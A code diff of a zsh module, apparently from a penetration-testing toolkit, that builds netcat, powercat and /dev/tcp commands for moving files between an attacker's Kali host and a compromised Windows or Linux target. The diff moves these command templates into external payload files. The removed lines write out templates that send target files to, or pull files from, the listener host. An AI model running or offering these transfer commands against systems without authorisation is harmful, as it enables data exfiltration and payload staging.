@@ -57,62 +57,43 @@ ii_fnc_pick_port() {
   return 1
 }
 
-# Build one target command. $1 shell, $2 method, $3 dir (up=target receives /
-# down=target sends), $4 mode (kl=kali listens / tl=target listens), $5 nc_path,
-# $6 lhost, $7 port, $8 file (target path). REPLY = the target-side command.
-ii_fnc_target_cmd() {
-  local shell="$1" method="$2" dir="$3" mode="$4" nc="$5" lhost="$6" port="$7" file="$8"
-  if [[ "$mode" == tl ]]; then
-    # Target listens; Kali dials it. Only listen-capable methods apply.
-    local bin="$nc"
-    [[ "$method" == busybox ]] && bin="busybox nc"
-    if [[ "$dir" == up ]]; then REPLY="${bin} -l -p ${port} > ${file}"
-    else REPLY="${bin} -l -p ${port} < ${file}"; fi
-    return 0
-  fi
-  # KLTC: target connects to lhost. Download adds -q 0 so the sender quits on
-  # stdin EOF (traditional nc does not half-close); verified on Kali nc v1.10.
-  local inner
-  if [[ "$dir" == up ]]; then inner="${nc} ${lhost} ${port} > ${file}"
-  else inner="${nc} -q 0 ${lhost} ${port} < ${file}"; fi
-  case "${shell}/${method}" in
-    cmd/nc|bash/nc) REPLY="$inner" ;;
-    cmd/power) REPLY="powershell.exe -NoProfile -Command \"${inner}\"" ;;
-    powershell/nc) REPLY="cmd /c \"${inner}\"" ;;
-    powershell/powercat)
-      if [[ "$dir" == up ]]; then REPLY="powercat.exe -c ${lhost} -p ${port} -o ${file}"
-      else REPLY="powercat.exe -c ${lhost} -p ${port} -i ${file}"; fi ;;
-    bash/devtcp)
-      if [[ "$dir" == up ]]; then REPLY="cat > ${file} < /dev/tcp/${lhost}/${port}"
-      else REPLY="cat ${file} > /dev/tcp/${lhost}/${port}"; fi ;;
-    bash/busybox)
-      if [[ "$dir" == up ]]; then REPLY="busybox nc ${lhost} ${port} > ${file}"
-      else REPLY="busybox nc -q 0 ${lhost} ${port} < ${file}"; fi ;;
-    *) return 1 ;;
-  esac
-  return 0
+# Payload set root: <module dir>/fast-nc-cmdgen/payloads, overridable with
+# II_FNC_SET_DIR. Layout: <dir>/<mode>/<os>/<shell>/<method>, one command
+# template per file using ${ncbin}/${lhost}/${port}/${file} tokens. kl = target
+# connects to Kali (download adds -q 0 so the sender quits on stdin EOF); tl =
+# target listens and is shell-agnostic, so it lives under the "any" segment.
+ii_fnc_set_root() {
+  REPLY="${II_FNC_SET_DIR:-${II_MODULE_FILE:A:h}/fast-nc-cmdgen/payloads}"
 }
 
-# Build the per-shell transfer-method catalog for a direction and mode. Sets
-# II_FNC_CATALOG to LABEL<TAB>COMMAND entries in display order.
+# Build the per-shell transfer-method catalog for a direction and mode from
+# the module payload set. Sets II_FNC_CATALOG to LABEL<TAB>COMMAND entries
+# sorted by label; LABEL is the os/shell/method path (e.g. win/cmd/nc).
 ii_fnc_build_catalog() {
   local shell="$1" dir="$2" mode="$3" nc="$4" lhost="$5" port="$6" file="$7"
+  local os seg_shell set_root entry label template
+  case "$shell" in
+    cmd|powershell) os=win ;;
+    bash) os=lin ;;
+  esac
+  if [[ "$mode" == tl ]]; then seg_shell='any'; else seg_shell="$shell"; fi
   typeset -g II_FNC_CATALOG=()
-  local -a methods=()
-  local method cmd
-  if [[ "$mode" == tl ]]; then
-    methods=(nc busybox)
-  else
-    case "$shell" in
-      cmd) methods=(nc power) ;;
-      powershell) methods=(nc powercat) ;;
-      bash) methods=(nc devtcp busybox) ;;
-    esac
-  fi
-  for method in "${methods[@]}"; do
-    ii_fnc_target_cmd "$shell" "$method" "$dir" "$mode" "$nc" "$lhost" "$port" "$file" || continue
-    cmd="$REPLY"
-    II_FNC_CATALOG+=("${method}"$'\t'"${cmd}")
+  ii_fnc_set_root
+  set_root="$REPLY"
+  [[ -d "$set_root" ]] || { print -u2 -- "ii: fast-nc-cmdgen: payload set not found: $set_root"; return 1; }
+  ii_pick_set_load "$set_root" "${dir}/${mode}/${os}/${seg_shell}" "${dir}/${mode}" || {
+    print -u2 -- "ii: fast-nc-cmdgen: no transfer methods for ${dir} ${mode} ${os}/${seg_shell}"; return 1; }
+  # zsh 5.9 list-init of an assoc array collapses to one pair; assign per key.
+  typeset -gA II_PICK_VARS=()
+  II_PICK_VARS[ncbin]="$nc"
+  II_PICK_VARS[lhost]="$lhost"
+  II_PICK_VARS[port]="$port"
+  II_PICK_VARS[file]="$file"
+  for entry in "${II_PICK_SET_ENTRIES[@]}"; do
+    label="${entry%%$'\t'*}"
+    template="${entry#*$'\t'}"
+    ii_pick_render "$template"
+    II_FNC_CATALOG+=("$label"$'\t'"$REPLY")
   done
 }
 
@@ -177,7 +158,7 @@ ii_fnc_upload() {
       --lfile) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-nc-cmdgen: --lfile needs a value'; return 2; }; lfile_val="$2"; shift ;;
       --rdir) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-nc-cmdgen: --rdir needs a value'; return 2; }; rdir_val="$2"; shift ;;
       --lport) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-nc-cmdgen: --lport needs a value'; return 2; }; lport_val="$2"; shift ;;
-      --pic) pic=1; if (( $# > 1 )) && [[ "$2" != --* ]]; then pic_keyword="$2"; shift; fi ;;
+      --pic|-pc) pic=1; if (( $# > 1 )) && [[ "$2" != --* ]]; then pic_keyword="$2"; shift; fi ;;
       --connect) connect=1 ;;
       *) print -u2 -- "ii: fast-nc-cmdgen: unknown upload option: $1"; return 2 ;;
     esac
@@ -188,7 +169,7 @@ ii_fnc_upload() {
   case "$shell_type" in
     cmd|powershell|bash) ;;
     '')
-      print -u2 -- 'ii: fast-nc-cmdgen: usage: ii m fast-nc-cmdgen upload --shell (cmd|powershell|bash) [--nc-path PATH] [--lfile P] [--rdir D] [--lport N] [--pic [KEYWORD]] [--connect]'
+      print -u2 -- 'ii: fast-nc-cmdgen: usage: ii m fast-nc-cmdgen upload --shell (cmd|powershell|bash) [--nc-path PATH] [--lfile P] [--rdir D] [--lport N] [--pic|-pc [KEYWORD]] [--connect]'
       return 2 ;;
     *) print -u2 -- "ii: fast-nc-cmdgen: unsupported shell type: $shell_type"; return 2 ;;
   esac
@@ -274,7 +255,7 @@ ii_fnc_upload() {
   local bytes header entry picked
   bytes="$(wc -c <"$lfile_val" | tr -d '[:space:]')"
 
-  ii_fnc_build_catalog "$shell_type" up "$mode" "$nc_path_val" "$lhost_val" "$port" "$rfile"
+  ii_fnc_build_catalog "$shell_type" up "$mode" "$nc_path_val" "$lhost_val" "$port" "$rfile" || return 1
 
   if (( pic )); then
     ii_pick_method fast-nc-cmdgen "$pic_keyword" "${II_FNC_CATALOG[@]}" || return $?
@@ -307,7 +288,7 @@ ii_fnc_download() {
       --rfile) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-nc-cmdgen: --rfile needs a value'; return 2; }; rfile_val="$2"; shift ;;
       --ldir) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-nc-cmdgen: --ldir needs a value'; return 2; }; ldir_val="$2"; shift ;;
       --lport) [[ $# -gt 1 ]] || { print -u2 -- 'ii: fast-nc-cmdgen: --lport needs a value'; return 2; }; lport_val="$2"; shift ;;
-      --pic) pic=1; if (( $# > 1 )) && [[ "$2" != --* ]]; then pic_keyword="$2"; shift; fi ;;
+      --pic|-pc) pic=1; if (( $# > 1 )) && [[ "$2" != --* ]]; then pic_keyword="$2"; shift; fi ;;
       --connect) connect=1 ;;
       *) print -u2 -- "ii: fast-nc-cmdgen: unknown download option: $1"; return 2 ;;
     esac
@@ -318,7 +299,7 @@ ii_fnc_download() {
   case "$shell_type" in
     cmd|powershell|bash) ;;
     '')
-      print -u2 -- 'ii: fast-nc-cmdgen: usage: ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) [--nc-path PATH] [--rfile P] [--ldir D] [--lport N] [--pic [KEYWORD]] [--connect]'
+      print -u2 -- 'ii: fast-nc-cmdgen: usage: ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) [--nc-path PATH] [--rfile P] [--ldir D] [--lport N] [--pic|-pc [KEYWORD]] [--connect]'
       return 2 ;;
     *) print -u2 -- "ii: fast-nc-cmdgen: unsupported shell type: $shell_type"; return 2 ;;
   esac
@@ -394,7 +375,7 @@ ii_fnc_download() {
   local outfile="$REPLY"
 
   local header entry picked
-  ii_fnc_build_catalog "$shell_type" down "$mode" "$nc_path_val" "$lhost_val" "$port" "$rfile_val"
+  ii_fnc_build_catalog "$shell_type" down "$mode" "$nc_path_val" "$lhost_val" "$port" "$rfile_val" || return 1
 
   if (( pic )); then
     ii_pick_method fast-nc-cmdgen "$pic_keyword" "${II_FNC_CATALOG[@]}" || return $?
@@ -421,8 +402,8 @@ ii_fnc_download() {
 ii_module_fast_nc_cmdgen_run() {
   local subcommand="${1:-}"
   if [[ -z "$subcommand" ]]; then
-    print -r -- 'usage: ii m fast-nc-cmdgen upload   --shell (cmd|powershell|bash) [--nc-path PATH] [--lfile P] [--rdir D] [--lport N] [--pic [KEYWORD]] [--connect]'
-    print -r -- '       ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) [--nc-path PATH] [--rfile P] [--ldir D] [--lport N] [--pic [KEYWORD]] [--connect]'
+    print -r -- 'usage: ii m fast-nc-cmdgen upload   --shell (cmd|powershell|bash) [--nc-path PATH] [--lfile P] [--rdir D] [--lport N] [--pic|-pc [KEYWORD]] [--connect]'
+    print -r -- '       ii m fast-nc-cmdgen download --shell (cmd|powershell|bash) [--nc-path PATH] [--rfile P] [--ldir D] [--lport N] [--pic|-pc [KEYWORD]] [--connect]'
     return 0
   fi
   shift
